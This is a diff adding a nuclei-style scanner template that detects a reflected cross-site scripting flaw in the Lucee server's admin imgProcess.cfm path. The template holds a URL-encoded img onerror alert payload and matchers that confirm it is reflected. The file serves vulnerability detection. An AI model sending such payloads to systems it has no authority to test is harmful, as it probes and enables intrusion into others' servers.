@@ -1,0 +1,36 @@
+id: lucee-xss
+name: Lucee - Cross-Site Scripting
+author: incogbyte
+severity: high
+description: Lucee contains a cross-site scripting vulnerability. It allows remote attackers to inject arbitrary JavaScript into the responses returned by the server.
+tags:
+- lucee
+- xss
+- unauth
+- intrusive
+- vuln
+- nuclei
+references:
+- https://www.acunetix.com/vulnerabilities/web/lucee-server-arbitrary-file-creation/
+info:
+  cwe-id: CWE-79
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+variables:
+  randstr: qTClhxVzrA8iHn4a
+requests:
+- method: GET
+  path:
+  - /lucees3ezf%3cimg%20src%3da%20onerror%3dalert('qTClhxVzrA8iHn4a')%3elujb7/admin/imgProcess.cfm
+  - /lucee/lucees3ezf%3cimg%20src%3da%20onerror%3dalert('qTClhxVzrA8iHn4a')%3elujb7/admin/imgProcess.cfm
+  redirects: false
+  stop-at-first-match: true
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <img src=a onerror=alert('qTClhxVzrA8iHn4a')>
+    - MissingIncludeException
+    - lucee-err
